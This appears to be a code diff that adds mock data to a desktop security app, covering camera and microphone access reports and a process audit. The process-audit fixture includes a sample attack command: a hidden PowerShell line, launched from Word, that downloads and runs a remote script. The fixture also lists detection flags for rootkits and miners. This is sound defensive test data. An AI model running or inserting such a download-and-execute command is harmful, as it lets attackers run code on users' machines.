@@ -396,6 +396,13 @@ export async function mockInvoke<T>(command: string, args: Record<string, unknow
       return faceLockMock(args.args as string[]) as T;
     case "facelock_update":
       return "FaceLock installed and running." as T;
+    case "get_sensor_report":
+      return sensorMock() as T;
+    case "audit_processes":
+      return processAuditMock() as T;
+    case "reset_sensor_access":
+    case "open_privacy_pane":
+      return undefined as T;
     default:
       throw new Error(`mock: unknown command ${command}`);
   }
@@ -507,4 +514,112 @@ function faceLockMock([command, target, value, extra]: string[]) {
     default:
       return { ok: true };
   }
+}
+
+function processAuditMock() {
+  const now = Date.now();
+  return {
+    supported: true,
+    scannedAtMs: now,
+    durationMs: 1840,
+    processCount: 412,
+    views: [
+      { name: "System list", detail: "NtQuerySystemInformation", count: 412 },
+      { name: "Toolhelp32", detail: "CreateToolhelp32Snapshot", count: 412 },
+      { name: "EnumProcesses", detail: "the PSAPI process list", count: 412 },
+      { name: "Direct probe", detail: "OpenProcess on every possible process id", count: 413 },
+    ],
+    hidden: [
+      {
+        pid: 7316,
+        name: "svch0st.exe",
+        exePath: "C:\\ProgramData\\svch0st.exe",
+        seenBy: [],
+        missingFrom: ["System list", "Toolhelp32", "EnumProcesses"],
+        severity: "high",
+        message: "Answers when asked for directly, but every process listing leaves it out: the way rootkits hide a process",
+      },
+    ],
+    findings: [
+      {
+        pid: 9120,
+        parentPid: 4410,
+        name: "powershell.exe",
+        exePath: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        parentName: "WINWORD.EXE",
+        commandLine: "powershell -nop -windowstyle hidden -c IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a.ps1')",
+        userId: null,
+        cpuPercent: 2.1,
+        startedMs: now - 600_000,
+        signature: null,
+        severity: "high",
+        flags: [
+          { code: "shell-from-document-app", severity: "high", message: "powershell.exe was started by WINWORD.EXE: a browser or document app opening a command shell is how many attacks begin" },
+          { code: "download-and-run", severity: "high", message: "Downloads a PowerShell script and runs it in memory" },
+          { code: "hidden-window", severity: "medium", message: "Runs PowerShell in a hidden window" },
+        ],
+      },
+      {
+        pid: 5532,
+        parentPid: 1,
+        name: "updater",
+        exePath: "C:\\Users\\you\\AppData\\Local\\Temp\\updater.exe",
+        parentName: "explorer.exe",
+        commandLine: "updater.exe --silent",
+        userId: null,
+        cpuPercent: 96,
+        startedMs: now - 3_600_000,
+        signature: null,
+        severity: "high",
+        flags: [
+          { code: "temp-folder", severity: "high", message: "Runs from a temporary or public folder, where malware drops its programs" },
+          { code: "high-cpu", severity: "medium", message: "Uses 96% of a CPU core while also looking suspicious (miners do this)" },
+        ],
+      },
+      {
+        pid: 2210,
+        parentPid: 1,
+        name: "Code Helper",
+        exePath: "C:\\Program Files\\Old\\helper.exe",
+        parentName: null,
+        commandLine: "",
+        userId: null,
+        cpuPercent: 0,
+        startedMs: now - 86_400_000,
+        signature: null,
+        severity: "info",
+        flags: [{ code: "deleted-executable", severity: "info", message: "Running an older copy whose file was replaced, usually by an update. Restart it to use the new version" }],
+      },
+    ],
+    systemFlags: [],
+    error: null,
+  };
+}
+
+function sensorMock() {
+  const now = Date.now();
+  const app = (bundleId: string, name: string) => ({ bundleId, name, path: `/Applications/${name}.app`, system: false });
+  const zoom = app("us.zoom.xos", "zoom.us");
+  const chrome = app("com.google.Chrome", "Google Chrome");
+  const slack = app("com.tinyspeck.slackmacgap", "Slack");
+  return {
+    supported: true,
+    active: [{ kind: "microphone", app: zoom, startMs: now - 12 * 60_000, endMs: null }],
+    sessions: [
+      { kind: "microphone", app: zoom, startMs: now - 12 * 60_000, endMs: null },
+      { kind: "camera", app: zoom, startMs: now - 12 * 60_000, endMs: now - 2 * 60_000 },
+      { kind: "camera", app: chrome, startMs: now - 3 * 3_600_000, endMs: now - 3 * 3_600_000 + 25 * 60_000 },
+      { kind: "screen", app: slack, startMs: now - 5 * 3_600_000, endMs: now - 5 * 3_600_000 + 8 * 60_000 },
+    ],
+    historySinceMs: now - 24 * 3_600_000,
+    grants: [
+      { kind: "camera", app: zoom, access: "allowed", changedMs: now - 40 * 86_400_000 },
+      { kind: "microphone", app: zoom, access: "allowed", changedMs: now - 40 * 86_400_000 },
+      { kind: "camera", app: chrome, access: "allowed", changedMs: now - 200 * 86_400_000 },
+      { kind: "microphone", app: slack, access: "denied", changedMs: now - 10 * 86_400_000 },
+      { kind: "screen", app: slack, access: "allowed", changedMs: now - 10 * 86_400_000 },
+    ],
+    grantsError: null,
+    error: null,
+  };
 }
